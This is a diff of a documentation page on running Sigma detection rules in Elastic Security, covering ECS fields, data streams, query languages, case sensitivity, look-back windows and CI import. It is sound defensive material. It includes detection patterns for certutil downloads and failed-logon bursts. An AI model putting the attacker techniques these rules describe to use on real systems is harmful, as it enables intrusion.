@@ -1,22 +1,22 @@
 # Elastic
 
-> Set up Elastic Security for alerting, then ES|QL, EQL and Lucene on ECS data, rule schedules, actions, exceptions and where to run the rules.
+> The path from Elastic Agent to an alert in Kibana, then Sigma rules converted, shipped and tuned in Elastic Security or ElastAlert 2.
 
 Source: https://detection.studio/docs/elastic
 
-In Elastic, Windows data arrives under ECS (Elastic Common Schema) names in one data stream per integration, rules come in three query languages, and they run in Kibana's detection engine or ElastAlert 2. Each choice changes what a converted Sigma rule matches.
+Elastic fixes field names and types when an event is stored, and Kibana detects by querying the stored events on a schedule. So a converted rule's matches depend on the data stream it reads, the type of each field and the query language you convert to. The sections below follow an event from the agent to an alert, then ship Sigma rules along the same path.
 
 > [!TIP] Page summary
-> - Check the eight [alerting requirements](#alerting-setup) before blaming a rule.
-> - Convert with the `ecs_windows` pipeline and replace `from *` with your data streams in a pipeline.
-> - Pick the language by job: EQL for string matching and sequences, ES|QL for counts and hunts.
-> - Pin pySigma-backend-elasticsearch 2.3.0 or later, and use `.caseless` fields for Lucene and KQL rules on Elastic Defend data.
-> - Convert with `-O loopback_time=4`, then set the indices, timestamp override and action with [one `jq` step](#indices-override-and-actions) before import.
-> - Keep lasting exclusions in Sigma filters, suppress noisy but correct rules on `host.name` and `user.name`, and mark `low` rules as building blocks.
+> - Detections run in Kibana as scheduled queries. Elastic Defend is the exception and detects on the host.
+> - Convert with the `ecs_windows` pipeline, and replace `from *` with your data streams.
+> - Use EQL for sequences and string matching, and ES|QL for counts and hunts.
+> - Pin pySigma-backend-elasticsearch 2.3.0 or later, as older ES|QL output is case-sensitive.
+> - Set the look-back, timestamp override, indices and action [before import](#indices-override-and-actions).
+> - When a rule stays quiet, check the eight [alerting requirements](#alerting-setup).
 
 ## Elastic architecture
 
-Elastic Agent collects and sends events, an ingest pipeline in Elasticsearch renames their fields, and Kibana's detection engine queries the stored result on a schedule. Matches become documents in an alerts index, and a connector sends them on.
+Kibana's detection engine runs each rule as a query against Elasticsearch, then writes the matches to an alerts index. Elastic Agent only collects and sends, an ingest pipeline renames the fields on arrival, and a connector sends alerts on.
 
 <Flow title="From a host to an alert" mode="push" :steps="[
   { label: 'Elastic Agent', kind: 'service', sub: 'integration policy', etl: ['extract', 'buffer'], group: 'Host', icon: 'elastic' },
@@ -26,87 +26,29 @@ Elastic Agent collects and sends events, an ingest pipeline in Elasticsearch ren
   { label: 'Connector', kind: 'action', sub: 'webhook, Slack, Jira', via: 'alerts' },
 ]" />
 
-Elastic Defend is the exception, as it detects and blocks on the host itself. Its alerts arrive in `logs-endpoint.alerts-*`, and they reach the Alerts page only when the prebuilt [Endpoint Security rule](https://github.com/elastic/detection-rules/blob/main/rules/integrations/endpoint/elastic_endpoint_security.toml) is enabled to copy them there.
+Elastic Defend is the exception and detects on the host itself, where it can also block. Its alerts arrive in `logs-endpoint.alerts-*`, and they reach the Alerts page only when the prebuilt [Endpoint Security rule](https://github.com/elastic/detection-rules/blob/main/rules/integrations/endpoint/elastic_endpoint_security.toml) is enabled to copy them there.
 
-## Common layouts
+### Elastic vocabulary
 
-Elastic publishes one [reference architecture](https://www.elastic.co/docs/deploy-manage/reference-architectures) that suits security data, and a set of [ingest architectures](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures) to feed it.
+Most Elastic terms describe how events are stored, which is where field names and types are settled.
 
-| Published layout | Choose it when |
+| Term | Meaning |
 |---|---|
-| [Hot/frozen cluster](https://www.elastic.co/docs/deploy-manage/reference-architectures/hotfrozen-high-availability) across three availability zones | You keep months of logs. Rules search the hot tier, which has replicas |
-| Elastic Agent straight to Elasticsearch | Hosts can reach the cluster. Start here |
-| Elastic Agent to [Logstash](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-ls) to Elasticsearch | You need a disk queue, extra enrichment or a second destination |
-| Elastic Agent to [Kafka](https://www.elastic.co/docs/manage-data/ingest/ingest-reference-architectures/agent-kafka-es) to Elasticsearch | Your company already runs Kafka as its message bus |
+| Integration | A package for one product, with agent settings, an ingest pipeline and field mappings |
+| Data stream | Where one integration's events are stored, such as `logs-windows.sysmon_operational-default` |
+| ECS | Elastic Common Schema, the shared field names that integrations map to |
+| Mapping | The type of each field, fixed when the event is stored. It decides whether a match is case-sensitive |
+| Space | A separate area of Kibana with its own rules and alerts |
+| Detection rule | A query, a schedule, a look-back and its actions, stored in Kibana |
+| Connector | A saved destination for alerts, such as a webhook, Slack or Jira |
 
-### Layouts to avoid
+## Getting data in
 
-| Layout | Effect on detections | Replacement |
-|---|---|---|
-| One Elasticsearch node | A failure stops every rule and can lose data. Elastic [advises against it](https://www.elastic.co/docs/deploy-manage/production-guidance/availability-and-resilience/resilience-in-small-clusters) in production | Two data nodes and a tiebreaker, the smallest layout Elastic calls suitable |
-| Two Elasticsearch nodes | The cluster survives the loss of one particular node only | Add the tiebreaker node |
-| One Kibana instance | Rules run inside Kibana, so they stop whenever it restarts | A second instance, which [shares the rule queue](https://www.elastic.co/docs/deploy-manage/production-guidance/kibana-task-manager-scaling-considerations) and raises capacity |
-| Several ElastAlert replicas with the same rules | Every match alerts once per replica | [One instance per set of rules](#elastalert-or-elastic-security) |
+Each integration writes to its own data streams under ECS names, so a rule needs the right stream and the right field names.
 
-### Elastic on Kubernetes
+### ECS fields
 
-[Elastic Cloud on Kubernetes](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s) (ECK) is Elastic's operator for Elasticsearch, Kibana, Elastic Agent and Logstash. It handles rolling upgrades and TLS certificates, and it [generates the encryption keys](https://www.elastic.co/docs/deploy-manage/deploy/cloud-on-k8s/k8s-kibana-advanced-configuration) that Kibana instances have to share. Back up that secret, because the API keys stored with your rules can't be read without it. ECK comes in a Basic and an Enterprise tier.
-
-## Alerting setup
-
-A converted rule alerts only when all eight of these are in place.
-
-| Requirement | Where it is set | When it is missing |
-|---|---|---|
-| Detections are [turned on](https://www.elastic.co/docs/solutions/security/detect-and-alert/turn-on-detections) | [Kibana and Elasticsearch settings](#turn-on-detections), then one visit per space | The Alerts page says "Let's set up your detection engine" |
-| Integrations collect the logs | The agent policy: System for the Security log, Windows for Sysmon and PowerShell, or Elastic Defend | The data stream doesn't exist, and the rule's last response is **Warning** |
-| The rule searches those streams | `index` in the rule, or `FROM` in [ES\|QL](#data-streams) | It succeeds with no alerts, or reads the whole cluster |
-| The rule's last editor may read them | That user's [role](https://www.elastic.co/docs/solutions/security/detect-and-alert/detections-privileges), as the rule runs on an API key with a copy of their rights | A warning about read privileges, or no alerts |
-| The window is wider than the ingest delay | [Interval, look-back and timestamp override](#interval-and-look-back) | Late events are skipped |
-| Data stays hot for a day | The lifecycle policy, with [at least 24 hours](https://www.elastic.co/docs/solutions/security/detect-and-alert/set-rule-data-sources) in the hot tier | Slow or failed runs once data moves to cold or frozen |
-| An action is attached | A connector, plus [`actions` in the rule](#indices-override-and-actions) | Alerts wait in Kibana until somebody opens the page |
-| Failed runs raise an alarm | The [Rule Monitoring tab](https://www.elastic.co/docs/solutions/security/detect-and-alert/monitor-rule-executions) and the [execution check](https://detection.studio/docs/detection-as-code/deployment#rule-executed) | A failed rule looks the same as a quiet one |
-
-> [!WARNING] The last person to save a rule lends it their rights
-> On Elastic Stack, saving a rule creates an API key from the editor's current privileges. If someone without access to `logs-endpoint.*` fixes a typo, the rule keeps running and stops matching. Import rules from CI as one service user whose role can read every source stream and use the connectors, and have that user save the rule again after its role changes. Turning a rule off and on [doesn't refresh the key](https://www.elastic.co/docs/troubleshoot/security/detection-rules).
-
-### Turn on detections
-
-Elastic Cloud needs only the visit to **Detection rules (SIEM)** by a user with enough rights, and Serverless has detections on from the start. A self-managed cluster also needs HTTPS between Elasticsearch and Kibana and these settings.
-
-```yaml [kibana.yml]
-xpack.encryptedSavedObjects.encryptionKey: '<at least 32 random characters>'
-```
-
-```yaml [elasticsearch.yml]
-xpack.security.enabled: true
-```
-
-Keep the encryption key in your secret store and use the same one on every Kibana node. After changing it, restart every detection rule, as Elastic's setup page asks. Repeat the visit to the rules page in each Kibana space that will hold rules.
-
-### Custom ingest pipelines
-
-Elastic's counterpart to Splunk's [props and transforms](https://detection.studio/docs/splunk#props-and-transforms) is the ingest pipeline. Leave an integration's own pipeline alone, as an upgrade replaces it. It calls a second pipeline named after the dataset with `@custom` on the end, if one exists. This one tags domain controllers, so a rule can filter on `labels.tier`.
-
-```json [Hand-written: PUT _ingest/pipeline/logs-system.security@custom]
-{
-  "processors": [
-    {
-      "set": {
-        "field": "labels.tier",
-        "value": "domain-controller",
-        "if": "ctx.host?.name != null && ctx.host.name.startsWith('dc-')"
-      }
-    }
-  ]
-}
-```
-
-A new field also needs a mapping in the component template of the same name. Elastic's [custom pipeline tutorial](https://www.elastic.co/docs/reference/fleet/data-streams-pipeline-tutorial) covers both, and [troubleshooting ingest pipelines](https://www.elastic.co/docs/troubleshoot/elasticsearch/troubleshoot-ingest-pipelines) shows how to add `event.ingested` to data from your own shippers.
-
-## ECS fields
-
-Elastic Agent stores Windows data under [Elastic Common Schema](https://www.elastic.co/docs/reference/ecs) names, so every conversion needs the `ecs_windows` pipeline. The common process fields map one to one.
+Every Windows conversion needs the `ecs_windows` pipeline, which turns Sigma's Sysmon-style names into [ECS](https://www.elastic.co/docs/reference/ecs). The common process fields map one to one.
 
 | Sigma | ECS |
 |---|---|
@@ -116,11 +58,11 @@ Elastic Agent stores Windows data under [Elastic Common Schema](https://www.elas
 | `ParentImage` | `process.parent.executable` |
 | `EventID` (Security) | `event.code` |
 
-Hand edits go wrong on Security log fields without an ECS name. `LogonType` stays under `winlog.event_data` as the string `"3"`, while the System integration also writes a readable `winlog.logon.type` (`Network`, `NewCredentials`), which Elastic's own rules query. Pick one per rule. `event.code` is a string too, so keep the quotes in `event.code=="4625"` or ES|QL rejects the comparison.
+Some Security log fields have no ECS name, so check hand edits that touch them. `LogonType` stays under `winlog.event_data` as the string `"3"`, while the System integration also writes a readable `winlog.logon.type` such as `Network`. Pick one per rule. The number in `event.code` is a string too, so keep the quotes in `event.code=="4625"` or ES|QL rejects the comparison.
 
-## Data streams
+### Data streams
 
-A converted ES|QL rule starts with `from *` and reads every index in the cluster. This pipeline names the streams for every `process_creation` rule at once.
+Name the streams in a pipeline. Without one, a converted ES|QL rule starts with `from *` and reads every index in the cluster. This one does it for every `process_creation` rule.
 
 ```sigma live targets="esql@ecs_windows"
 title: Certutil download
@@ -150,7 +92,7 @@ postprocessing:
         category: process_creation
 ```
 
-Add one postprocessing step per [log source](https://detection.studio/docs/coverage/telemetry) category, using the streams your integrations write.
+Add one step per [log source](https://detection.studio/docs/coverage/telemetry) category, using the streams your integrations write.
 
 | Integration | Data stream | Sigma log source |
 |---|---|---|
@@ -161,11 +103,33 @@ Add one postprocessing step per [log source](https://detection.studio/docs/cover
 | Elastic Defend | `logs-endpoint.events.process-*` | `windows / process_creation` |
 
 > [!WARNING] Overlaps and gaps
-> A host running both Sysmon and Elastic Defend alerts twice, so pick one stream per group of hosts in the pipeline. Security events from Windows Event Forwarding go to `logs-windows.forwarded-*`, so a pipeline that names only `logs-system.security-*` misses every forwarded host.
+> A host running both Sysmon and Elastic Defend alerts twice, so pick one stream per group of hosts. Security events from Windows Event Forwarding go to `logs-windows.forwarded-*`, so a pipeline that names only `logs-system.security-*` misses every forwarded host.
 
-## Three query languages
+### Custom ingest pipelines
 
-The certutil rule below converts to ES|QL, EQL and Lucene, and a fourth time to ES|QL with the Elastic Defend pipeline. Sigma promises that `contains` ignores case, so the uppercase test event is the one each output has to catch.
+Your own parsing belongs in a `@custom` pipeline. An upgrade replaces the one that ships with the integration. The integration's pipeline calls a second one, named after the dataset with `@custom` on the end, if it exists. This is Elastic's counterpart to Splunk's [props and transforms](https://detection.studio/docs/splunk#props-and-transforms). This one tags domain controllers, so a rule can filter on `labels.tier`.
+
+```json [Hand-written: PUT _ingest/pipeline/logs-system.security@custom]
+{
+  "processors": [
+    {
+      "set": {
+        "field": "labels.tier",
+        "value": "domain-controller",
+        "if": "ctx.host?.name != null && ctx.host.name.startsWith('dc-')"
+      }
+    }
+  ]
+}
+```
+
+A new field also needs a mapping in the component template of the same name. Elastic's [custom pipeline tutorial](https://www.elastic.co/docs/reference/fleet/data-streams-pipeline-tutorial) covers both, and [troubleshooting ingest pipelines](https://www.elastic.co/docs/troubleshoot/elasticsearch/troubleshoot-ingest-pipelines) shows how to add `event.ingested` to data from your own shippers.
+
+## Searching
+
+### Three query languages
+
+Choose the language by the job, and check how each one treats case. Sigma promises that `contains` ignores case, so all of these queries should find the uppercase event below. The fourth target adds the Elastic Defend pipeline.
 
 ```sigma live targets="esql@ecs_windows,eql@ecs_windows,lucene@ecs_windows,esql@ecs_windows+ecs_windows_elastic_defend" focus="7-9"
 title: Certutil download
@@ -185,31 +149,65 @@ detection:
 ]
 ```
 
-Both events pass in the test engine, which follows Sigma, but the converted queries differ.
-
 | Language | Use it for | Case-insensitive `contains` |
 |---|---|---|
 | ES\|QL | Stats, hunting, rare values | Yes from backend 2.3.0, which wraps fields in `to_lower` and lowers the value. `re` stays case-sensitive unless you add `\|i`. |
 | EQL | Sequences (`sequence by host.id`) | Yes, with `:` and `like~`. |
 | Lucene / KQL | Discover, dashboards, simple rules | Depends on the field's mapping. |
 
-Pin the backend version in CI and keep an uppercase event in your tests, so a regression fails the build, as the [CI engines job](https://detection.studio/docs/detection-as-code/deployment#run-it-in-the-siem) does in a real Elasticsearch. If you edit converted ES|QL by hand, keep the `to_lower` calls and write values in lowercase.
+Keep an uppercase event in your tests and pin the backend version, so a regression fails the build. The [CI engines job](https://detection.studio/docs/detection-as-code/deployment#run-it-in-the-siem) runs that check in a real Elasticsearch. If you edit converted ES|QL by hand, keep the `to_lower` calls and write values in lowercase.
 
 > [!FIELD] SigmaHQ, 2026
-> [pySigma-backend-elasticsearch 2.3.0](https://pypi.org/project/pysigma-backend-elasticsearch/2.3.0/), released on 17 December 2026, made ES|QL output case-insensitive. Rules converted with 2.2.1 or earlier still compare raw fields, so reconvert and redeploy them. In [elastic/detection-rules](https://github.com/elastic/detection-rules), more than 80 hand-written rules call `TO_LOWER` for the same reason.
+> [pySigma-backend-elasticsearch 2.3.0](https://pypi.org/project/pysigma-backend-elasticsearch/2.3.0/), released on 17 December 2026, made ES|QL output case-insensitive. Rules converted with 2.2.1 or earlier still compare raw fields, so reconvert and redeploy them.
 
-## Case sensitivity
+### Case sensitivity
 
-Elasticsearch follows the field's mapping. A `keyword` field compares exact bytes, and a `wildcard` field, which Elastic Defend uses for `process.command_line`, is case-sensitive unless the query asks otherwise. So the Lucene output above would miss the uppercase event in a real cluster. ES|QL [`LIKE` and `RLIKE`](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/esql/functions-operators/operators.md) treat even a `text` field as `keyword`, so the backend lowers both sides there.
+The field's mapping decides whether a Lucene or KQL rule ignores case. A `keyword` field compares exact bytes, and so does a `wildcard` field, which Elastic Defend uses for `process.command_line`. The Lucene output above would miss the uppercase event in a real cluster.
 
-The fourth target adds the `ecs_windows_elastic_defend` [pipeline](https://detection.studio/docs/data-quality/field-mapping), which moves `process.executable` and the parent fields to their `.caseless` subfields. These are `keyword` fields with a `lowercase` normalizer, which Elasticsearch [applies](https://github.com/elastic/elasticsearch/blob/main/docs/reference/elasticsearch/mapping-reference/normalizer.md) to the search term in Lucene and KQL queries, so use them in those rules.
+On Elastic Defend data, add the `ecs_windows_elastic_defend` [pipeline](https://detection.studio/docs/data-quality/field-mapping). It moves `process.executable` and the parent fields to their `.caseless` subfields, where Elasticsearch [lowercases](https://github.com/elastic/elasticsearch/blob/main/docs/reference/elasticsearch/mapping-reference/normalizer.md) both the stored value and the search term.
 
 > [!WARNING] `.caseless` stops at 1,024 characters
-> In the [Elastic Defend mapping](https://github.com/elastic/endpoint-package/blob/main/package/endpoint/data_stream/process/fields/fields.yml), `process.command_line.caseless` has `ignore_above: 1024`. A longer command line is stored in the main field but not in `.caseless`, so a query on `.caseless` doesn't see it. Encoded PowerShell often runs past that length.
+> In the [Elastic Defend mapping](https://github.com/elastic/endpoint-package/blob/main/package/endpoint/data_stream/process/fields/fields.yml), `process.command_line.caseless` has `ignore_above: 1024`. A longer command line is stored in the main field only, so a query on `.caseless` doesn't see it. Encoded PowerShell often runs past that length.
 
-## Rule types
+## Alerting
 
-Decide the Kibana rule type first, as a query written for one type rarely moves to another.
+An alert needs a rule type that fits the question, a window that covers late events and an action that tells somebody.
+
+### Alerting setup
+
+A converted rule alerts only when all eight of these are in place.
+
+| Requirement | Where it is set | When it is missing |
+|---|---|---|
+| Detections are [turned on](https://www.elastic.co/docs/solutions/security/detect-and-alert/turn-on-detections) | [Kibana and Elasticsearch settings](#turn-on-detections), then one visit per space | The Alerts page says "Let's set up your detection engine" |
+| Integrations collect the logs | The agent policy: System for the Security log, Windows for Sysmon and PowerShell, or Elastic Defend | The data stream doesn't exist, and the rule's last response is **Warning** |
+| The rule searches those streams | `index` in the rule, or `FROM` in [ES\|QL](#data-streams) | It succeeds with no alerts, or reads the whole cluster |
+| The rule's last editor may read them | That user's [role](https://www.elastic.co/docs/solutions/security/detect-and-alert/detections-privileges), as the rule runs on an API key with a copy of their rights | A warning about read privileges, or no alerts |
+| The window is wider than the ingest delay | [Interval, look-back and timestamp override](#interval-and-look-back) | Late events are skipped |
+| Data stays hot for a day | The lifecycle policy, with [at least 24 hours](https://www.elastic.co/docs/solutions/security/detect-and-alert/set-rule-data-sources) in the hot tier | Slow or failed runs once data moves to cold or frozen |
+| An action is attached | A connector, plus [`actions` in the rule](#indices-override-and-actions) | Alerts wait in Kibana until somebody opens the page |
+| Failed runs raise an alarm | The [Rule Monitoring tab](https://www.elastic.co/docs/solutions/security/detect-and-alert/monitor-rule-executions) and the [execution check](https://detection.studio/docs/detection-as-code/deployment#rule-executed) | A failed rule looks the same as a quiet one |
+
+> [!WARNING] The last person to save a rule lends it their rights
+> On Elastic Stack, saving a rule creates an API key from the editor's current privileges. If someone without access to `logs-endpoint.*` fixes a typo, the rule keeps running and stops matching. Import rules from CI as one service user whose role can read every source stream and use the connectors, and have that user save the rule again after its role changes. Turning a rule off and on [doesn't refresh the key](https://www.elastic.co/docs/troubleshoot/security/detection-rules).
+
+### Turn on detections
+
+A self-managed cluster needs HTTPS between Elasticsearch and Kibana, plus these settings, before it can run a rule. Serverless has detections on from the start. On Elastic Cloud and self-managed stacks, a user with enough rights has to open **Detection rules (SIEM)** once in each Kibana space that will hold rules.
+
+```yaml [kibana.yml]
+xpack.encryptedSavedObjects.encryptionKey: '<at least 32 random characters>'
+```
+
+```yaml [elasticsearch.yml]
+xpack.security.enabled: true
+```
+
+Keep the encryption key in your secret store and use the same one on every Kibana node. After changing it, restart every detection rule, as Elastic's setup page asks.
+
+### Rule types
+
+Decide the Kibana rule type before you convert. A query written for one type rarely moves to another.
 
 | You want to find | Rule type | Sigma source |
 |---|---|---|
@@ -220,9 +218,9 @@ Decide the Kibana rule type first, as a query written for one type rarely moves 
 | A value seen for the first time | New terms | No Sigma equivalent |
 
 > [!TIP] Turn a noisy Sigma rule into a new terms rule
-> Convert the rule to `lucene`, paste the query into a new terms rule, and set `new_terms_fields` to `["host.id", "user.name"]` with `history_window_start: now-30d`. A certutil rule that fires daily then alerts only when a user runs it on a host for the first time in 30 days. The [new terms guide](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/new-terms.md) allows up to three fields and warns against absolute dates. Keep high-cardinality fields such as `process.command_line` out, or every event looks new.
+> Convert the rule to `lucene`, paste the query into a new terms rule, and set `new_terms_fields` to `["host.id", "user.name"]` with `history_window_start: now-30d`. A certutil rule that fires daily then alerts only when a user runs it on a host for the first time in 30 days. Keep fields such as `process.command_line` out, or every event looks new.
 
-EQL sequences catch behaviour whose strings you can't predict. Five failed logons followed by a success takes three lines.
+Sequences are EQL's strength. They catch behaviour whose strings you can't predict. Five failed logons followed by a success takes three lines.
 
 ```eql [EQL: failed logons, then a success]
 sequence by user.name with maxspan=10m
@@ -230,55 +228,9 @@ sequence by user.name with maxspan=10m
   [authentication where event.outcome == "success"]
 ```
 
-## Counting failed logons
+### Counting failed logons
 
-The correlation below counts failed logons per source address and fires at 20 in ten minutes. Before reading on, look at the events and try to fix the base rule so that only remote logon failures are counted.
-
-```sigma live tutorial targets="lucene@ecs_windows,esql@ecs_windows,eql@ecs_windows" focus="7-9"
-title: Failed logon
-id: 5b7c2d91-3e4f-4a6b-8c9d-0e1f2a3b4c5d
-name: failed_remote_logon
-logsource:
-  product: windows
-  service: security
-detection:
-  selection:
-    EventID: 4625
-  condition: selection
----
-title: Many failed logons from one source
-correlation:
-  type: event_count
-  rules:
-    - failed_remote_logon
-  group-by:
-    - IpAddress
-  timespan: 10m
-  condition:
-    gte: 20
-level: medium
-```
-```json events
-[
-  {"_expect": true, "_note": "A remote client fails a network logon as alice", "EventID": 4625, "LogonType": 3, "TargetUserName": "alice", "IpAddress": "203.0.113.5"},
-  {"_expect": true, "_note": "A remote client fails an RDP logon as bob", "EventID": 4625, "LogonType": 10, "TargetUserName": "bob", "IpAddress": "198.51.100.7"},
-  {"_expect": false, "_note": "The backup service account fails a service logon", "EventID": 4625, "LogonType": 5, "TargetUserName": "svc_backup", "IpAddress": "-"},
-  {"_expect": false, "_note": "Carol mistypes her password at the local console", "EventID": 4625, "LogonType": 2, "TargetUserName": "carol", "IpAddress": "127.0.0.1"}
-]
-```
-```json replay
-[
-  {"note": "One address fails twenty network logons in five minutes", "alert": true, "every": "15s", "events": [
-    {"_times": 20, "EventID": 4625, "LogonType": 3, "TargetUserName": "alice", "IpAddress": "203.0.113.5"}
-  ]},
-  {"note": "A service retries a stale password forty times", "alert": false, "every": "10s", "events": [
-    {"_times": 40, "EventID": 4625, "LogonType": 5, "TargetUserName": "svc_backup", "IpAddress": "-"}
-  ]}
-]
-```
-
-> [!SUCCESS]- Show the answer
-> `EventID: 4625` counts every failed logon, including a service retrying a stale password with no remote source, so a busy file server can reach 20 on its own. Restrict the base rule to network (type 3) and remote interactive (type 10) logons.
+Each target handles a ten-minute window differently, so check how yours counts before you trust a threshold. This correlation fires at 20 failed remote logons from one address.
 
 ```sigma live targets="lucene@ecs_windows,esql@ecs_windows,eql@ecs_windows" focus="7-12"
 title: Failed remote logon
@@ -326,33 +278,15 @@ level: medium
 ]
 ```
 
-The three targets count in different ways.
-
 | Target | Output | Catch |
 |---|---|---|
 | `lucene` | Query DSL with a `terms` aggregation and `bucket_selector` | A `_search` body for the Elasticsearch API |
 | `esql` | Fixed ten-minute buckets with `date_trunc` | 12 failures at 10:08 and 8 at 10:11 do not reach 20 |
 | `eql` | `sequence by source.ip` with `runs=20` | EQL [limits](https://github.com/elastic/elasticsearch/blob/main/docs/reference/query-languages/eql/eql-syntax.md) `runs` to 100 |
 
-## Hunting with ES|QL
+### Interval and look-back
 
-Hunt in Discover's ES|QL mode by stacking a behaviour on the field that should be boring and reading the rarest values. This hand-written query finds unusual parents of `certutil.exe` over two weeks. Parents on one or two hosts are leads, and the common ones are candidate exclusions. Once you have a lead, Timeline's [Correlation tab](https://github.com/elastic/docs-content/blob/main/solutions/security/investigate/timeline.md) runs EQL sequences next to the investigation's alerts.
-
-```esql [ES|QL: rare certutil parents (hand-written)]
-from logs-endpoint.events.process-*, logs-windows.sysmon_operational-*
-| where @timestamp > now() - 14 days
-  and event.action in ("start", "Process creation")
-  and to_lower(process.name) == "certutil.exe"
-| stats runs = count(*), hosts = count_distinct(host.id) by process.parent.executable
-| where hosts <= 2
-| sort runs asc
-```
-
-Elastic's own [hunts](https://github.com/elastic/detection-rules/tree/main/hunting) mostly use this shape. When a hunt finds a pattern you want an alert for, write it as a Sigma rule rather than saving the ES|QL, so it gets test events, a filter file and every backend.
-
-## Interval and look-back
-
-A rule that **Runs every** 5 minutes with 1 minute of **Additional look-back time** searches the last 6 minutes on each run, and the overlap doesn't produce duplicate alerts. Look-back covers a rule that starts late, but not an agent that was offline for 20 minutes, whose events arrive with an old `@timestamp`. For those [late events](https://detection.studio/docs/time#late-events), set a **timestamp override** on `event.ingested`.
+A rule needs a window wider than its interval, plus a timestamp override for events that arrive late. One that **runs every** 5 minutes with 1 minute of **additional look-back time** searches the last 6 minutes, and the overlap doesn't produce duplicate alerts. That covers a rule that starts late, but an agent that was offline for 20 minutes sends events with an old `@timestamp` that only an override on `event.ingested` finds ([late events](https://detection.studio/docs/time#late-events)).
 
 | Situation | What goes wrong | Fix |
 |---|---|---|
@@ -361,16 +295,20 @@ A rule that **Runs every** 5 minutes with 1 minute of **Additional look-back tim
 | Kibana down for an hour | Every rule has a gap | [Fill rule gaps](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/fill-rule-gaps.md) manually or automatically |
 | Aggregating ES\|QL with long look-back | Overlap is counted twice | Keep look-back short, or suppress by the `BY` fields |
 
-In [elastic/detection-rules](https://github.com/elastic/detection-rules/tree/main/rules/windows), 484 of the 505 Windows rules search `now-9m` on a 5 minute interval, and 444 set `timestamp_override = "event.ingested"`, while the converter's `siem_rule` formats default to 1 minute of look-back and no override, so set the schedule with backend options and add the override in the [next step](#indices-override-and-actions).
+Widen the converter's defaults, which are 1 minute of look-back and no override. In [elastic/detection-rules](https://github.com/elastic/detection-rules/tree/main/rules/windows), 484 of the 505 Windows rules search `now-9m` on a 5 minute interval, and 444 use `event.ingested`. Backend options set the first, and the [next section](#indices-override-and-actions) adds the second.
 
 ```bash
 sigma convert -t esql -p ecs_windows -f siem_rule_ndjson \
   -O schedule_interval=5 -O loopback_time=4 rules/ > rules.ndjson
 ```
 
-**Max alerts per run** (`max_signals`, default 100) also limits each run, capped by the Kibana setting `xpack.alerting.rules.run.alerts.max` and, in ES|QL, the query's `LIMIT`. A rule matching thousands of hosts in a worm outbreak stops at 100, so raise it for the few rules that should fire fleet-wide, such as ransomware precursors.
+Raise **Max alerts per run** (`max_signals`, default 100) for the few rules that should fire fleet-wide, such as ransomware precursors. A rule matching thousands of hosts otherwise stops at 100. The Kibana setting `xpack.alerting.rules.run.alerts.max` caps it, and so does an ES|QL query's `LIMIT`.
 
-## Indices, override and actions
+## Shipping Sigma rules
+
+Convert to `siem_rule_ndjson`, finish the file with `jq`, and import it from CI, because an edit made in Kibana is overwritten at the next import.
+
+### Indices, override and actions
 
 The converter leaves three settings for you. Its Lucene and EQL rules search a default list of index patterns, no format sets a timestamp override, and every rule has `"actions": []`. Create the connector in Kibana first, then pass its ID to this filter, which finishes a file of `process_creation` rules.
 
@@ -390,11 +328,21 @@ jq -c --arg connector "$CONNECTOR_ID" \
   -f finish.jq rules.ndjson > rules.ready.ndjson
 ```
 
-With `summary: true` the webhook gets one message per run that found something. Use `summary: false` for one per alert. An action added in the Kibana form is lost at the next deployment, as an import that overwrites a rule [replaces its actions](https://www.elastic.co/docs/solutions/security/detect-and-alert/manage-detection-rules) with the ones in the file. Actions also need a [paid tier](#elastalert-or-elastic-security).
+With `summary: true` the webhook gets one message per run that found something. Use `summary: false` for one per alert. Keep actions in this file, as an import that overwrites a rule [replaces its actions](https://www.elastic.co/docs/solutions/security/detect-and-alert/manage-detection-rules) with the ones it contains. Actions also need a [paid tier](#elastalert-or-elastic-security).
 
-## Converted rule fixes
+### Import from CI
 
-Elastic's [prebuilt rules](https://github.com/elastic/detection-rules) handle edge cases the converter leaves to you, so copy these habits before import.
+One request loads the file, and `overwrite=true` replaces rules that share a `rule_id`, so CI can run it on every merge. It comes from Kibana's own [import script](https://github.com/elastic/kibana/blob/main/x-pack/solutions/security/plugins/security_solution/server/lib/detection_engine/scripts/import_rules.sh).
+
+```bash
+curl -u "$KIBANA_USER:$KIBANA_PASSWORD" -H 'kbn-xsrf: true' -H 'elastic-api-version: 2023-10-31' \
+  -X POST "$KIBANA_URL/api/detection_engine/rules/_import?overwrite=true" \
+  --form file=@rules.ready.ndjson
+```
+
+### Converted rule fixes
+
+Review converted rules for four habits that Elastic follows in its [prebuilt rules](https://github.com/elastic/detection-rules).
 
 | Habit | Reason |
 |---|---|
@@ -403,17 +351,11 @@ Elastic's [prebuilt rules](https://github.com/elastic/detection-rules) handle ed
 | List spellings in KQL, as in `process.name:(CMD.EXE or Cmd.exe or cmd.exe)` | Keyword fields compare with case |
 | Use triple-quoted strings for paths in ES\|QL `LIKE` | Backslash escapes both the pattern and the string literal |
 
-This command, from Kibana's own [import script](https://github.com/elastic/kibana/blob/main/x-pack/solutions/security/plugins/security_solution/server/lib/detection_engine/scripts/import_rules.sh), loads the file. `overwrite=true` replaces rules that share a `rule_id`, so CI can run it on every merge.
+## Tuning and hunting
 
-```bash
-curl -u "$KIBANA_USER:$KIBANA_PASSWORD" -H 'kbn-xsrf: true' -H 'elastic-api-version: 2023-10-31' \
-  -X POST "$KIBANA_URL/api/detection_engine/rules/_import?overwrite=true" \
-  --form file=@rules.ready.ndjson
-```
+### Exceptions or Sigma filters
 
-## Exceptions or Sigma filters
-
-Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md) live in Kibana, attached to a rule or a shared list, while Sigma [filters](https://detection.studio/docs/filtering) live in Git and are merged into the query at conversion, so a reimport keeps them.
+Keep lasting exclusions in Sigma [filters](https://detection.studio/docs/filtering), and treat Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions/security/detect-and-alert/add-manage-exceptions.md) as an inbox. Analysts add exceptions during triage, and a weekly review moves the lasting ones into Git.
 
 | | Elastic exception | Sigma filter |
 |---|---|---|
@@ -422,98 +364,20 @@ Elastic [exceptions](https://github.com/elastic/docs-content/blob/main/solutions
 | Wildcards | `matches` operator, on `keyword`, `text` or `wildcard` fields | `endswith`, `contains` and other modifiers |
